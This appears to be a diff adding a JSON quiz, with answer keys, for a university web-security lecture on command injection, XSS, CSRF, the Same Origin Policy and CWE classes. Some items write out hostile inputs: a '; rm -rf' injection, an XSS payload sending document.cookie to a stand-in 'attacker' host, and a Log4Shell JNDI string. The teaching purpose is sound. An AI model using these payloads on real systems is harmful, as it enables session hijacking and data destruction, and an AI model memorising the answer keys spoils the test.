@@ -1,0 +1,409 @@
+{
+  "title": "Adversarial thinking II",
+  "questions": [
+    {
+      "type": "scq",
+      "question": "Why does the course stress that HTTP is **stateless**?",
+      "options": [
+        "Each request is executed without knowledge of the previous ones, so the state (e.g. the login) must travel inside requests: cookies",
+        "Because HTTP does not keep connections encrypted",
+        "Because servers cannot store any data",
+        "Because each request must contain the user's password"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: neither browser nor server keeps state by HTTP itself; sessions are rebuilt on top with cookies, which every application re-implements (one reason why CSRF defences are hard)."
+    },
+    {
+      "type": "scq",
+      "question": "What is a **cookie**, and what makes it **ambient authority**?",
+      "options": [
+        "A small piece of data stored by the browser; every request to its site automatically carries it, whoever caused the request",
+        "A file the server stores about each user; it holds the user's password",
+        "A script run by the browser; it can read any site's data",
+        "A token the user types at each login; it proves who they are"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: cookies create sessions (and track users). Whoever makes your browser send a request to bank.com uses your session: the subject is implicit, as in `open(\"file\")` (Lecture 3)."
+    },
+    {
+      "type": "scq",
+      "question": "What is the **CWE** (Common Weakness Enumeration)?",
+      "options": [
+        "MITRE's database of software errors that lead to vulnerabilities: \"what not to do\"",
+        "A list of published vulnerabilities in specific products (CVE)",
+        "A threat modelling method enumerating six types of threats",
+        "A standard for encrypting web traffic"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9. STRIDE (Lecture 8) reasons about what the adversary can do; the CWE lists known errors not to repeat. CVEs (Lecture 0) are concrete vulnerabilities, e.g. Log4Shell."
+    },
+    {
+      "type": "scq",
+      "question": "What is an **origin**, for the Same Origin Policy?",
+      "options": [
+        "The triple (protocol, host, port)",
+        "The domain name only",
+        "The IP address of the server",
+        "The full URL, path included"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: `https://example.com/a` and `https://example.com/b` have the same origin; a different protocol, host (www.) or port does not."
+    },
+    {
+      "type": "scq",
+      "question": "What does the **Same Origin Policy** do?",
+      "options": [
+        "It stops scripts of one origin from reading data of another origin, and only lets them send \"simple\" requests (GET, POST)",
+        "It stops any request from one site to another",
+        "It encrypts cookies so other sites cannot use them",
+        "It checks that every POST comes from the site's own pages"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: exceptions are granted by the other origin through CORS headers. It does **not** stop a cross-site POST, hence CSRF."
+    },
+    {
+      "type": "mcq",
+      "question": "Which are the three CWE classes (2011)?",
+      "options": [
+        "Insecure interaction between components",
+        "Risky resource management",
+        "Porous defenses",
+        "Weak cryptography",
+        "Social engineering"
+      ],
+      "answer": [
+        0,
+        1,
+        2
+      ],
+      "explanation": "Lecture 9: unsanitized data between subsystems; acting on unsanitized inputs / resources; defences that miss checks or only partly cover (broken complete mediation)."
+    },
+    {
+      "type": "scq",
+      "question": "`GET /skirt.php?sku=123&lang=en`. Where are the parameters, and what should a GET **not** do?",
+      "options": [
+        "In the URL's query string; it should not change data on the server",
+        "In the request body; it should not read data",
+        "In a cookie; it should not be cached",
+        "In the URL; it should not be used by search engines"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: GET parameters after `?`, separated by `&`; POST data in the body. A GET *should* be side-effect free, but nothing enforces it (`GET /user/delete?id=123` crawled by a search engine deletes a user)."
+    },
+    {
+      "type": "order",
+      "question": "Put the lifetime of a **GET** request to a PHP page in order.",
+      "items": [
+        "The browser sends `GET /index.php` with its headers",
+        "The web server sees `.php` and passes the request to the PHP interpreter",
+        "PHP runs the script and builds the HTML as a string",
+        "The web server sends the HTML back to the browser, which renders it"
+      ],
+      "explanation": "Lecture 9: PHP builds pages on the fly from `$_GET`, `$_POST`, `$_SESSION`; `echo` outputs HTML."
+    },
+    {
+      "type": "scq",
+      "question": "Why does a PHP login page answer a POST with `header('Location: /dashboard.php')`?",
+      "options": [
+        "Post/Redirect/Get: refreshing the page then repeats a GET, not the form submission",
+        "To protect against CSRF",
+        "To encrypt the password",
+        "Because PHP cannot answer a POST with a page"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: it avoids submitting the form twice. It is not a CSRF defence."
+    },
+    {
+      "type": "scq",
+      "question": "This script lists a user's folder. Which input deletes everything under `/home`?",
+      "options": [
+        "`; rm -rf`",
+        "`../ctroncoso`",
+        "`<script>alert(1)</script>`",
+        "`ctroncoso && ls`"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9, CWE-78: `;` ends `ls -l /home/` and starts a new command, `rm -rf` (recursive, without asking), run with the **server's** privileges. `../` is path traversal (a listing), `<script>` is XSS (harmless in a shell), `&& ls` runs a harmless second command.",
+      "code": "$userName = $_POST[\"userName\"];   // no check!\n$command  = 'ls -l /home/' . $userName;\nsystem($command);"
+    },
+    {
+      "type": "scq",
+      "question": "Which fix of the course's command injection is the **fail-safe** one?",
+      "options": [
+        "Accept only usernames made of letters and digits (a whitelist), and reject anything else",
+        "Reject inputs containing `;` (a blacklist)",
+        "Run the script as root so that `rm` fails safely",
+        "Hide the script's URL"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 4's sanitization rule (and Lecture 9's \"in practice\"): positively verify. A blacklist of `;` forgets `&&`, `|`, backticks, newlines... Running as root makes it worse; hiding is obscurity."
+    },
+    {
+      "type": "scq",
+      "question": "A page does `echo 'Welcome, ' . $_GET['userName'];`. Which URL makes the victim's browser send her cookie to the attacker?",
+      "options": [
+        "`welcome.php?userName=<script>location=\"http://attacker/submit?cookie=\"+document.cookie</script>`",
+        "`welcome.php?userName=; rm -rf`",
+        "`welcome.php?userName=../../etc/passwd`",
+        "`welcome.php?userName=admin' OR '1'='1`"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9, CWE-79 (XSS): the script is pasted into the page and runs in the victim's browser **as the trusted site**, so `document.cookie` is that site's cookie (session hijack). The others are command injection, path traversal and SQL injection, which do nothing here.",
+      "code": "$username = $_GET['userName'];   // no check!\necho '<div class=\"header\"> Welcome, ' . $username . '</div>';"
+    },
+    {
+      "type": "order",
+      "question": "Put the steps of the course's **XSS** attack in order.",
+      "items": [
+        "The adversary injects a malicious script into the website through the XSS flaw",
+        "The victim requests the page with the injected code",
+        "The page is served, downloading the script to the victim's machine",
+        "The victim's browser runs it and sends her cookie for that site to the attacker"
+      ],
+      "explanation": "Lecture 9: the browser trusts the site, the site trusted the input. With the session cookie the attacker logs in as the victim without credentials."
+    },
+    {
+      "type": "scq",
+      "question": "Why are injection attacks so pervasive, according to the course?",
+      "options": [
+        "Cross-subsystem sanitization is hard: subsystem A (PHP) must know the valid inputs of subsystem B (shell, HTML parser, SQL engine)",
+        "Because PHP has no string functions",
+        "Because browsers run every script they receive by design",
+        "Because SQL is a secret language"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: never bring low (user) data into high (OS, server, page) without sanitization (BIBA, Lecture 4), and sanitize **for the destination**: `htmlspecialchars` for HTML, prepared statements for SQL, no shell for program arguments."
+    },
+    {
+      "type": "scq",
+      "question": "The HR script below pays from the account of the logged-in user. A logged-in victim visits the attacker's page, which auto-submits a hidden form to `payStudent.php` with firstname=Malicious, lastname=Student, amount=1000 CHF. What happens?",
+      "options": [
+        "1000 CHF go from the victim's account to the Malicious Student: her cookie made the session check pass",
+        "Nothing: the session check fails because the request comes from another site",
+        "The Same Origin Policy blocks the POST",
+        "The money goes from the attacker's account, since he wrote the form"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9, CWE-352: the browser attaches the HR cookie (ambient authority), `$_SESSION` names the victim (origin account), `$_POST` names the attacker (destination). SOP allows sending a simple POST.",
+      "code": "session_start();\nif (! session_is_registered(\"username\")) { exit; }\n$origin = findAccount($_SESSION['username']);\n$dest   = findAccount($_POST['firstname'], $_POST['lastname']);\nsend_money($origin, $dest, $_POST['amount']);"
+    },
+    {
+      "type": "scq",
+      "question": "CSRF is an instance of which earlier problem?",
+      "options": [
+        "The confused deputy, enabled by ambient authority (Lecture 3)",
+        "The covert channel (Lecture 4)",
+        "The replay attack (Lecture 7)",
+        "The man in the middle (Lecture 5)"
+      ],
+      "answer": 0,
+      "explanation": "The victim's browser (the deputy) is confused into an action that seems authorized by her. Like the pay-per-use compiler writing into `bill` with its own rights."
+    },
+    {
+      "type": "tf",
+      "question": "The Same Origin Policy stops CSRF, because the attacker's page and the HR site have different origins.",
+      "answer": false,
+      "explanation": "SOP stops **reading** another origin's data, and still lets a page **send** simple requests (GET, POST). CSRF only sends; it never needs to read the answer (Lecture 9)."
+    },
+    {
+      "type": "flow",
+      "question": "Complete the CSRF attack: what the browser keeps after login, the HTTP method of the forged request, and the classic problem CSRF is an instance of.",
+      "nodes": {
+        "login": "Victim logs into the HR site",
+        "cookie": {
+          "blank": [
+            "cookie",
+            "session cookie",
+            "cookies",
+            "a cookie"
+          ]
+        },
+        "visit": "Victim visits the attacker's page",
+        "post": {
+          "blank": [
+            "POST",
+            "a POST",
+            "POST request"
+          ]
+        },
+        "pay": "HR accepts the session and pays the attacker",
+        "cd": {
+          "blank": [
+            "confused deputy",
+            "the confused deputy",
+            "confused deputy problem"
+          ]
+        }
+      },
+      "rows": [
+        [
+          "login"
+        ],
+        [
+          "cookie"
+        ],
+        [
+          "visit"
+        ],
+        [
+          "post"
+        ],
+        [
+          "pay"
+        ],
+        [
+          "cd"
+        ]
+      ],
+      "edges": [
+        [
+          "login",
+          "cookie",
+          "browser stores"
+        ],
+        [
+          "cookie",
+          "visit"
+        ],
+        [
+          "visit",
+          "post",
+          "hidden form + victim's cookie"
+        ],
+        [
+          "post",
+          "pay"
+        ],
+        [
+          "pay",
+          "cd",
+          "an instance of"
+        ]
+      ],
+      "explanation": "Lecture 9's four steps: log in, the browser keeps the **cookie**, a malicious page makes the browser send a **POST** to HR with the attacker's data and the victim's cookie, HR accepts and pays. A **confused deputy** (Lecture 3) enabled by ambient authority.",
+      "img": "img/w09-csrf.svg"
+    },
+    {
+      "type": "mcq",
+      "question": "Which **defences against CSRF** does the course list?",
+      "options": [
+        "Check the Referer or Origin header",
+        "Make as many requests as possible side-effect free (GET)",
+        "An anti-CSRF token the attacker cannot guess",
+        "Re-authentication for every action",
+        "SameSite cookies (Strict / Lax / None)",
+        "Enabling the Same Origin Policy",
+        "Encrypting the cookie"
+      ],
+      "answer": [
+        0,
+        1,
+        2,
+        3,
+        4
+      ],
+      "explanation": "Lecture 9. SOP is already on and does not help; an encrypted cookie is still sent automatically. SameSite is the most effective (browser default) but not complete (e.g. a GET that changes state)."
+    },
+    {
+      "type": "scq",
+      "question": "Why does an **anti-CSRF token** work?",
+      "options": [
+        "The genuine form carries a fresh unguessable value; the forged form cannot contain it, as an old answer cannot contain a fresh challenge",
+        "It encrypts the form fields",
+        "It hides the form from the attacker's page",
+        "It makes the cookie expire faster"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9 links it to Lecture 7's challenge-response: freshness the attacker cannot predict. It is also a capability: proof of authority handed over explicitly, not ambient."
+    },
+    {
+      "type": "num",
+      "question": "For the Same Origin Policy, how many of these URLs have the **same origin** as `https://example.com/a`?\n`https://example.com/b` · `http://example.com/a` · `https://www.example.com/a` · `https://example.com:5000/a` · `https://example.com/a/b?x=1`",
+      "answer": 2,
+      "explanation": "Same (protocol, host, port): `https://example.com/b` and `https://example.com/a/b?x=1` (path and query do not count) → **2**. `http` changes the protocol, `www.` the host, `:5000` the port."
+    },
+    {
+      "type": "scq",
+      "question": "Apple Mac OS X once installed updates without verifying their authenticity (CVE-2008-3438). Which CWE, and what is the fix?",
+      "options": [
+        "CWE-494, download of code without integrity check: verify a signature before installing",
+        "CWE-79, XSS: escape the update's HTML",
+        "CWE-307, too many attempts: limit downloads",
+        "CWE-311, missing encryption: encrypt the update"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: the TCB under the control of the adversary; once in the TCB, any property can be violated. Encryption gives no integrity (Lecture 5); a **signature** does (Lecture 6)."
+    },
+    {
+      "type": "scq",
+      "question": "A news site includes JavaScript from an advertiser's server. Which CWE does it risk?",
+      "options": [
+        "CWE-829: inclusion of functionality from an untrusted control sphere",
+        "CWE-78: OS command injection",
+        "CWE-22: path traversal",
+        "CWE-759: hash without salt"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: the advertiser's script runs with the page's authority. Frames isolate (imperfectly) parts of a page."
+    },
+    {
+      "type": "mcq",
+      "question": "Which pairs (porous defence → lecture it implements badly) are right?",
+      "options": [
+        "CWE-759, one-way hash without a salt → authentication (Lecture 7)",
+        "CWE-862, missing authorization → access control (Lectures 3–4)",
+        "CWE-250, execution with unnecessary privileges → least privilege (Lecture 2)",
+        "CWE-327, broken or risky crypto → cryptography (Lectures 5–6)",
+        "CWE-807, reliance on untrusted inputs in a security decision → covert channels (Lecture 4)"
+      ],
+      "answer": [
+        0,
+        1,
+        2,
+        3
+      ],
+      "explanation": "Lecture 9's \"each porous defence is a lecture\". CWE-807 is about sanitization and BIBA (Lecture 4), not covert channels."
+    },
+    {
+      "type": "scq",
+      "question": "Which class do the **buffer overflow family** (CWE-120, 131, 190) and path traversal (CWE-22) belong to?",
+      "options": [
+        "Risky resource management",
+        "Insecure interaction between components",
+        "Porous defenses",
+        "None: they are hardware bugs"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9: the system acts on unsanitized inputs and mis-manages resources (memory, paths). XSS, CSRF and command injection are insecure interaction between components."
+    },
+    {
+      "type": "scq",
+      "question": "Log4Shell (Lecture 0): a chat message `${jndi:ldap://attacker/obj}` was logged and made the server run the attacker's code. In Lecture 9's terms, which description fits best?",
+      "options": [
+        "Insecure interaction between components plus untrusted code entering the TCB: unsanitized low input reached a high component that fetched and ran code",
+        "A CSRF: the server was a confused deputy for the attacker's browser",
+        "A porous defence: a missing encryption of the chat",
+        "A covert channel through the logs"
+      ],
+      "answer": 0,
+      "explanation": "The course closes on it: the root cause is always trusting input you do not control. The logger (high) took low data unsanitized (BIBA), and loaded remote code (CWE-829/494)."
+    },
+    {
+      "type": "mcq",
+      "question": "A bank's transfer page uses `GET /transfer?to=X&amount=Y` with cookie-based sessions, and its cookies are `SameSite=Lax`. Which statements are right?",
+      "options": [
+        "A GET that changes state breaks the \"side-effect free\" defence",
+        "Lax cookies are still sent on top-level GET navigations, so a link can still forge a transfer",
+        "An anti-CSRF token in the request would stop the forged link",
+        "SameSite solves every CSRF, so the bank is safe",
+        "SOP blocks the forged link because it comes from another site"
+      ],
+      "answer": [
+        0,
+        1,
+        2
+      ],
+      "explanation": "Lecture 9: SameSite solves many cases but not a state-changing GET. Make transfers POST with a token (a fresh secret the attacker cannot guess)."
+    }
+  ]
+}
